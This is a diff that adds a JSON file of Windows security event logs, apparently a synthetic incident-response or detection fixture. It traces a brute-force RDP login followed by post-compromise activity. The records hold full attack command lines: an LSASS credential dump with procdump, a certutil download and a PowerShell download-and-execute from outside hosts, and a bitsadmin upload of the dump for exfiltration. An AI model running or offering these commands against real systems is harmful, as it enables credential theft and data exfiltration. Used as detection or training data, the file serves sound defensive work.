@@ -1,0 +1,164 @@
+[
+  {
+    "TimeCreated": "2026-04-19T08:20:05Z",
+    "EventID": 4625,
+    "LogonType": 10,
+    "SubjectUserName": "svc_backup",
+    "WorkstationName": "WS-042",
+    "IpAddress": "185.220.101.45",
+    "FailureReason": "%%2313",
+    "LogonProcessName": "NtLmSsp",
+    "AuthenticationPackageName": "NTLM",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:20:18Z",
+    "EventID": 4625,
+    "LogonType": 10,
+    "SubjectUserName": "svc_backup",
+    "WorkstationName": "WS-042",
+    "IpAddress": "185.220.101.45",
+    "FailureReason": "%%2313",
+    "LogonProcessName": "NtLmSsp",
+    "AuthenticationPackageName": "NTLM",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:20:31Z",
+    "EventID": 4624,
+    "LogonType": 10,
+    "SubjectUserName": "svc_backup",
+    "WorkstationName": "WS-042",
+    "IpAddress": "185.220.101.45",
+    "LogonProcessName": "NtLmSsp",
+    "AuthenticationPackageName": "NTLM",
+    "LogonGuid": "{00000000-0000-0000-0000-000000000000}",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:24:55Z",
+    "EventID": 4688,
+    "SubjectUserName": "svc_backup",
+    "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentProcessName": "C:\\Windows\\explorer.exe",
+    "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0AA==",
+    "ProcessId": "0x1a4c",
+    "ParentProcessId": "0x0e8c",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:25:08Z",
+    "EventID": 4688,
+    "SubjectUserName": "svc_backup",
+    "NewProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "ParentProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "cmd.exe /c whoami && net user && ipconfig /all",
+    "ProcessId": "0x2b10",
+    "ParentProcessId": "0x1a4c",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:27:38Z",
+    "EventID": 4688,
+    "SubjectUserName": "svc_backup",
+    "NewProcessName": "C:\\Windows\\Temp\\procdump64.exe",
+    "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "procdump64.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+    "ProcessId": "0x3c22",
+    "ParentProcessId": "0x2b10",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:28:56Z",
+    "EventID": 4688,
+    "SubjectUserName": "svc_backup",
+    "NewProcessName": "C:\\Windows\\System32\\certutil.exe",
+    "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "certutil.exe -urlcache -split -f http://185.220.101.45:8080/tool.exe C:\\Windows\\Temp\\tool.exe",
+    "ProcessId": "0x4d01",
+    "ParentProcessId": "0x2b10",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:30:45Z",
+    "EventID": 4688,
+    "SubjectUserName": "svc_backup",
+    "NewProcessName": "C:\\Windows\\System32\\bitsadmin.exe",
+    "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "bitsadmin /transfer exfiljob /upload http://cdn-delivery-fast.net/upload C:\\Windows\\Temp\\lsass.dmp",
+    "ProcessId": "0x5e14",
+    "ParentProcessId": "0x2b10",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:31:20Z",
+    "EventID": 4624,
+    "LogonType": 10,
+    "SubjectUserName": "svc_backup",
+    "WorkstationName": "SRV-DB-01",
+    "IpAddress": "10.0.1.42",
+    "LogonProcessName": "NtLmSsp",
+    "AuthenticationPackageName": "NTLM",
+    "Note": "IpAddress 10.0.1.42 is WS-042 internal IP — pivot from compromised workstation",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:32:15Z",
+    "EventID": 4688,
+    "SubjectUserName": "svc_backup",
+    "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentProcessName": "C:\\Windows\\explorer.exe",
+    "CommandLine": "powershell.exe -NoP -NonI -Exec Bypass -C \"Invoke-WebRequest -Uri http://cdn-delivery-fast.net/stage2.ps1 -OutFile C:\\Temp\\s2.ps1; .\\s2.ps1\"",
+    "ProcessId": "0x1b88",
+    "ParentProcessId": "0x0f20",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:33:10Z",
+    "EventID": 4688,
+    "SubjectUserName": "svc_backup",
+    "NewProcessName": "C:\\Windows\\System32\\xcopy.exe",
+    "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "xcopy /S /E C:\\Shares\\FinanceDB\\ C:\\Windows\\Temp\\staging\\",
+    "ProcessId": "0x2c44",
+    "ParentProcessId": "0x3a10",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:44:28Z",
+    "EventID": 4634,
+    "SubjectUserName": "svc_backup",
+    "LogonType": 10,
+    "WorkstationName": "WS-042",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:49:50Z",
+    "EventID": 4634,
+    "SubjectUserName": "svc_backup",
+    "LogonType": 10,
+    "WorkstationName": "SRV-DB-01",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T08:55:12Z",
+    "EventID": 4624,
+    "LogonType": 2,
+    "SubjectUserName": "john.doe",
+    "WorkstationName": "WS-101",
+    "IpAddress": "10.0.2.15",
+    "LogonProcessName": "User32",
+    "AuthenticationPackageName": "Negotiate",
+    "SubjectDomainName": "ACME"
+  },
+  {
+    "TimeCreated": "2026-04-19T09:00:05Z",
+    "EventID": 4624,
+    "LogonType": 5,
+    "SubjectUserName": "svc_sql",
+    "WorkstationName": "SRV-DB-01",
+    "LogonProcessName": "Advapi",
+    "AuthenticationPackageName": "Negotiate",
+    "SubjectDomainName": "ACME"
+  }
+]
